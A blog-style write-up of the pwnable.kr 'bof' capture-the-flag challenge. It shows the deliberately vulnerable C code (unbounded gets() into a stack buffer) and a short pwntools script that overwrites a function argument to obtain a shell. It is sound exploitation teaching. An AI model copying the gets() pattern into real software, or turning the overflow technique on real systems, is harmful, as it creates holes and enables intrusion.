@@ -1,0 +1,62 @@
+---
+title: 'pwnable.kr - bof'
+date: '2026-01-02'
+tags: ['pwn', 'binary exploitation', 'pwnable.kr', 'buffer overflow']
+draft: false
+images: []
+summary: 'the classic gets() overflow from pwnable.kr , smash the stack to overwrite a function argument and satisfy a check that looks impossible'
+authors: ['default']
+---
+
+## Solution
+
+this is one of the baby steps from pwnable.kr's toddler's bottle . super short , but its a nice clean
+intro to how a stack overflow actually lets you reach past your own buffer . heres the code :
+
+```c
+void func(int key){
+    char overflowme[32];
+    printf("overflow me : ");
+    gets(overflowme);              // smash me!
+    if(key == 0xcafebabe){
+        setregid(getegid(), getegid());
+        system("/bin/sh");
+    }
+    else{
+        printf("Nah..\n");
+    }
+}
+int main(int argc, char* argv[]){
+    func(0xdeadbeef);              // key is hardcoded to 0xdeadbeef
+    return 0;
+}
+```
+
+so main calls func with 0xdeadbeef , and inside func it checks key against 0xcafebabe . with that
+hardcoded argument the check can never pass legit . but look at the input , its gets , which has no
+bounds whatsoever . and key is an argument , so on the stack it sits above our overflowme buffer .
+which means if i overflow far enough i can straight up overwrite key with whatever i want .
+
+### the overflow
+
+all i need is the distance from the start of overflowme to where key lives . a quick look in gdb gives
+52 bytes . so i pad 52 bytes to walk right up to the argument , then slap 0xcafebabe on top of it
+
+```python
+from pwn import *
+
+# conn = remote("0", 9000)
+conn = process('./bof')
+
+buffer = b"a" * 52
+buffer += p32(0xcafebabe)
+conn.sendline(buffer)
+conn.interactive()
+```
+
+now when the code reads key it sees 0xcafebabe , the check passes , and we get our shell . easy but a
+good one to really understand before moving on .
+
+---
+
+**Challenge files and exploit** are up on my pwn repo here → [pwn / pwnable.kr/bof](https://github.com/HammadAhmedCheema/pwn/tree/main/pwnable.kr/bof)
